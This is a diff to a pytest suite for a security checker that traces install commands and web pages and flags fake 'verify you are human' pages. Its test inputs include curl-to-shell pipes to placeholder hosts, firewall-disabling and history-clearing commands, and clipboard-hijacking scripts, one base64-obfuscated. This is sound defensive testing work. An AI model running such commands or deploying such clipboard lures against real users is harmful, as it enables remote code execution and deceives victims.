@@ -202,7 +202,7 @@ def test_proofs(command, rule):
 
 
 def test_two_serious_signs_of_the_same_family_are_not_enough():
-    code = "curl https://a.example/x | sh; history -c; xattr -c /tmp/x"
+    code = "curl https://a.example/x | sh; ufw disable; xattr -c /tmp/x"
     report = check(code, {"https://a.example/x": "echo"})
     assert report.answer == "check"
     code += "; curl http://203.0.113.5/x | sh"
@@ -522,6 +522,21 @@ def test_a_variable_that_is_not_exported_stays_here():
     assert check("V=7; curl https://a.example/s | sh", pages).steps[-1].url == "https://b.example/none"
 
 
+@pytest.mark.parametrize(
+    ("command", "seen"),
+    [
+        ("pip install https://a.example/x.tar.gz", ("archive", "x.tar.gz")),
+        ("pip install git+https://github.com/a/b.git@v1", ("repository", "a/b")),
+        ("npm i -g https://a.example/x.tar.gz", ("archive", "x.tar.gz")),
+        ("docker run --rm -it -v $PWD:/w -p 80:80 --name=x a/b:1 sh", ("package", "docker a/b:1")),
+        ("docker pull ghcr.io/a/b", ("package", "docker ghcr.io/a/b")),
+    ],
+)
+def test_where_a_package_comes_from(command, seen):
+    steps = check(command, {"https://a.example/x.tar.gz": b"\x1f\x8b" + b"\0" * 50}).steps
+    assert seen in [(step.kind, step.name) for step in steps]
+
+
 def test_the_packages_a_script_chooses_between_are_one_step():
     choices = " ".join(f"{n}) npm install -g x@{n};;" for n in range(9))
     steps = check(f"case $(node -v) in {choices} esac; npm install -g y").steps
@@ -576,3 +591,47 @@ def test_the_neighbours_of_a_script_read_from_the_web_do_not_exist():
     pages = {RAW + "install.sh": "./lib/x.sh", RAW + "lib/x.sh": "true"}
     report = check(f"curl {RAW}install.sh | sh", pages, language="shell")
     assert [gap.reason for gap in report.gaps] == ["unknown_origin"]
+
+
+def page(text, script):
+    return {"https://a.example/p": f"<!doctype html><html><body>{text}<script>{script}</script></body></html>",
+            "https://a.example/s": "true"}  # fmt: skip
+
+
+@pytest.mark.parametrize(
+    "script",
+    [
+        "navigator.clipboard.writeText('curl https://a.example/s | bash')",
+        'const x = "curl https:\\/\\/a.example\\/s | bash"; b.onclick = () => navigator.clipboard.writeText(x)',
+        "navigator.clipboard.writeText(atob('Y3VybCBodHRwczovL2EuZXhhbXBsZS9zIHwgYmFzaA=='))",
+        "document.oncopy = e => e.clipboardData.setData('text/plain', `curl https://a.example/s | bash`)",
+    ],
+)
+def test_a_page_that_puts_a_command_in_the_clipboard(script):
+    report = check(
+        "https://a.example/p", page("Verify you are human: press Windows + R, then Ctrl + V", script)
+    )
+    assert report.steps[-1].url == "https://a.example/s"
+    assert rules(report) == {"fake_check"}
+    assert report.answer == "stop"
+
+
+def test_an_ordinary_page_with_a_button_to_copy():
+    copy = "navigator.clipboard.writeText('curl https://a.example/s | bash')"
+    report = check("https://a.example/p", page("Install it in one line. Windows and macOS.", copy))
+    assert (report.answer, report.steps[-1].url) == ("nothing_found", "https://a.example/s")
+    report = check("https://a.example/p", page("Hello", "navigator.clipboard.writeText('hello')"))
+    assert (report.answer, len(report.steps)) == ("nothing_found", 1)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "U=https://a.example; curl -fsSL $U/s | bash",
+        "curl -fsSL https://a.example/s | sudo bash -s -- --yes",
+        "wget -qO- 'https://a.example/s' | sh",
+        "bash <(curl -s https://a.example/s)",
+    ],
+)
+def test_a_command_that_can_be_read(command):
+    assert rules(check(command, {"https://a.example/s": "true"})) <= {"asks_admin"}
